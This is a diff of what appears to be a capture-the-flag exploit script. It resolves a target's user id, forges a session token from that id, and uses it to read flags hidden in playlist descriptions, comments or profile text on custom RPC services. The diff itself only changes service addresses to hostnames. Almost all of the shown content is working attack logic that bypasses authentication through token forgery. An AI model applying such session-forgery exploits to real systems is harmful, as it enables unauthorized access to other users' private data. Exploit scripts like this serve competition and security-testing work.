@@ -53,7 +53,7 @@ def main():
     user = loc["username"]; vuln = loc["vuln"]; pid = loc.get("playlist_id")
 
     # username -> uid via AUTH LOOKUP_USERNAME
-    t.connect(_svc_ip(1, "auth"), 9001)
+    t.connect("auth", 9001)
     r = _rpc(t, 1, 5, struct.pack("<32s", user.encode()))
     uid = struct.unpack("<Q", r[1:9])[0]
     t.close_target()
@@ -61,14 +61,14 @@ def main():
     tok = ("%016x" % uid + "0" * 20).encode()      # forged v1 session
 
     if vuln == 1:
-        t.connect(_svc_ip(1, "playlist"), 9003)
+        t.connect("playlist", 9003)
         vp = _rpc(t, 3, 3, struct.pack("<QQ36s", uid, pid, tok))
         blob = vp[1 + 8 + 64:1 + 8 + 64 + 512]      # description
     elif vuln == 2:
-        t.connect(_svc_ip(1, "comment"), 9004)
+        t.connect("comment", 9004)
         blob = _rpc(t, 4, 2, struct.pack("<QQ36s", uid, pid, tok))   # comments
     else:
-        t.connect(_svc_ip(1, "social"), 9002)
+        t.connect("social", 9002)
         gp = _rpc(t, 2, 7, struct.pack("<QQ36s", uid, uid, tok))
         blob = gp[1:1 + 512]                        # about
     flags = FLAG_RE.findall(blob)
